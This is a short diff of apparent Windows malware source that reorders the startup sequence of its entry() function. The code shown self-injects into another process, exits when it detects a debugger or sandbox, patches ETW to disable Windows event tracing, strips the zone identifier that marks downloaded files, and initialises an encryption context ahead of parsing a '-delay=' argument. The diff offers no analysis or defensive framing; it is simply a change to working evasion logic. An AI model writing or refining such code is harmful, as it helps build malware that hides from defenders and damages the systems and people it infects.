@@ -869,6 +869,12 @@ void entry() {
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
+    ECRYPT_init();
+    _mem_initialize();
+
+    if (hProv = gen_context()) {
+        _strip_zone();
+        _patch_etw();
     { const WCHAR* q = GetCommandLineW();
       while (q && *q) {
         if (q[0]==L'-' && q[1]==L'd' && q[2]==L'e' && q[3]==L'l' && q[4]==L'a' && q[5]==L'y' && q[6]==L'=') {
@@ -880,12 +886,6 @@ void entry() {
         q++;
       }
     }
-    ECRYPT_init();
-    _mem_initialize();
-
-    if (hProv = gen_context()) {
-        _strip_zone();
-        _patch_etw();
         /* hdr wipe disabled */
         int argc = 0;
         LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
